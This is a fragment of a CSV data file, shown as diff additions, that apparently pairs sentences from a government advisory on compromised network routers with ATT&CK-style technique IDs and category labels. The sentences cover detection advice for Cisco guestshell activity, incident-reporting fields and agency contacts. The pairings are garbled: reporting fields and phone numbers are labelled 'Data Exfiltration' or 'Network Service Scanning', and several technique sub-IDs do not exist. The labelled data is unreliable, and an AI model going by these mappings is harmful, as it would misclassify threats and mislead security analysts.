+T1003.003,Monitor network traffic,"Perform periodic inventories and integrity checks of device storage (e.g., bootflash:) to detect unexpected files created from the container.",23,True,True
+T1003.004,Monitor network traffic,Create alerts for guestshell disable / guestshell destroy and unexpected chvrf / dohost usage.,23,True,True
+T1003.005,Monitor network traffic,"Consider Cisco Embedded Event Manager (EEM) policies that snapshot state (running processes, container filesystem, storage listings) when these events occur.",23,True,True
+T1011.001,Initial Network Scanning,"Methods for initial access are a critical information gap for parties working to understand the scope, scale, and impact of these APT actors.",25,True,True
+T1212.001,Data Exfiltration,Password and associated techniques used to encrypt exfiltrated data;,25,False,False
+T1212.002,Data Exfiltration,Likely or confirmed compromised routing equipment connected to or used by government networks;,25,False,True
+T1212.003,Data Exfiltration,"Insights into how the compromised devices are tasked (i.e., how is traffic of interest selected for collection/redirection);",25,False,True
+T1212.004,Data Exfiltration,"Signs of compromise or persistence beyond the specific network devices themselves (e.g., additional targets, such as network operations staff, IT/corporate email, etc.).",25,False,True
+T1212.005,Data Exfiltration,"Date, time, and location of the incident;",25,False,True
+T1212.006,Data Exfiltration,Number of people affected;,25,False,True
+T1212.007,Data Exfiltration,Name of the submitting company or organization;,25,False,True
+T1212.008,Data Exfiltration,Designated point of contact.,25,False,True
+T1210.001,Network Service Scanning,"BfV Prevention/Economic Protection Unit: +49 30 18792-3322, wirtschaftsschutz@bfv.bund.de",26,False,True
+T1210.002,Network Service Scanning,"BSI Service-Center: +49 800 274 1000, service-center@bsi.bund.de",26,False,True
+T1210.003,Network Service Scanning,Italian External Intelligence and Security Agency (AISE): Visit https://www.sicurezzanazionale.gov.it/chi-siamo/organizzazione/aise.,26,False,True
+T1210.004,Network Service Scanning,Italian Internal Intelligence and Security Agency (AISI): Visit https://www.sicurezzanazionale.gov.it/chi-siamo/organizzazione/aisi.,26,False,True
+T1210.005,Network Service Scanning,Polish Foreign Intelligence Agency (AW): CTIteam@aw.gov.pl,26,False,True
+T1210.006,Network Service Scanning,Polish Military Counterintelligence Service (SKW): cyber.int@skw.gov.pl,26,False,True
